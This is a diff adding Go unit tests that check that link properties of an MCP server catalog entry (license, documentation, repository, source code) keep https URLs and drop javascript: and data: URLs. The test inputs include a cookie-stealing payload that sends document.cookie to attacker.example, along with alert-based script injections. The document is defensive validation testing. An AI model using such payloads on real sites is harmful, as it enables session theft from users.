@@ -1239,3 +1239,102 @@ func TestYamlMCPServerServerJSONNil(t *testing.T) {
 			"serverJson property should not be set when ServerJSON is nil")
 	}
 }
+
+func TestYamlMCPServerLinkURIValidation(t *testing.T) {
+	findProp := func(t *testing.T, record MCPServerProviderRecord, name string) *string {
+		t.Helper()
+		require.NotNil(t, record.Server)
+		require.NotNil(t, record.Server.Properties)
+		for _, prop := range *record.Server.Properties {
+			if prop.Name == name {
+				return prop.StringValue
+			}
+		}
+		return nil
+	}
+
+	tests := []struct {
+		name string
+		prop string
+		set  func(*yamlMCPServer, string)
+	}{
+		{"license_link", "license_link", func(s *yamlMCPServer, v string) { s.LicenseLink = &v }},
+		{"documentationUrl", "documentationUrl", func(s *yamlMCPServer, v string) { s.DocumentationUrl = &v }},
+		{"repositoryUrl", "repositoryUrl", func(s *yamlMCPServer, v string) { s.RepositoryUrl = &v }},
+		{"sourceCode", "sourceCode", func(s *yamlMCPServer, v string) { s.SourceCode = &v }},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name+" with https URL is stored", func(t *testing.T) {
+			server := &yamlMCPServer{Name: "server-valid-link"}
+			tc.set(server, "https://example.com/page")
+
+			record := server.ToMCPServerProviderRecord()
+			require.Nil(t, record.Error)
+			require.NotNil(t, record.Server)
+
+			value := findProp(t, record, tc.prop)
+			require.NotNil(t, value, "%s should be stored", tc.prop)
+			assert.Equal(t, "https://example.com/page", *value)
+		})
+
+		t.Run(tc.name+" with javascript URL is dropped", func(t *testing.T) {
+			server := &yamlMCPServer{Name: "server-script-link"}
+			tc.set(server, "javascript:fetch('https://attacker.example/'+document.cookie)")
+
+			record := server.ToMCPServerProviderRecord()
+			require.Nil(t, record.Error)
+			require.NotNil(t, record.Server)
+
+			assert.Nil(t, findProp(t, record, tc.prop),
+				"a javascript: %s must not be served to clients as a link target", tc.prop)
+		})
+	}
+}
+
+// sourceCode is documented as a source code location that may be a bare
+// "org/repo" reference rather than a URL, so it is not held to the http(s)
+// requirement the other link properties are.
+func TestYamlMCPServerSourceCodeReference(t *testing.T) {
+	sourceCodeProp := func(t *testing.T, record MCPServerProviderRecord) *string {
+		t.Helper()
+		require.NotNil(t, record.Server)
+		require.NotNil(t, record.Server.Properties)
+		for _, prop := range *record.Server.Properties {
+			if prop.Name == "sourceCode" {
+				return prop.StringValue
+			}
+		}
+		return nil
+	}
+
+	tests := []struct {
+		name  string
+		value string
+		kept  bool
+	}{
+		{name: "bare org/repo reference", value: "google/mcp", kept: true},
+		{name: "host-qualified reference", value: "github.com/google/mcp", kept: true},
+		{name: "https URL", value: "https://github.com/google/mcp", kept: true},
+		{name: "javascript URL", value: "javascript:alert(1)", kept: false},
+		{name: "data URL", value: "data:text/html,<script>alert(1)</script>", kept: false},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			value := tt.value
+			server := &yamlMCPServer{Name: "server-source-code", SourceCode: &value}
+
+			record := server.ToMCPServerProviderRecord()
+			require.Nil(t, record.Error)
+
+			stored := sourceCodeProp(t, record)
+			if tt.kept {
+				require.NotNil(t, stored, "sourceCode %q should be stored", tt.value)
+				assert.Equal(t, tt.value, *stored)
+			} else {
+				assert.Nil(t, stored, "sourceCode %q must not be served to clients as a link target", tt.value)
+			}
+		})
+	}
+}
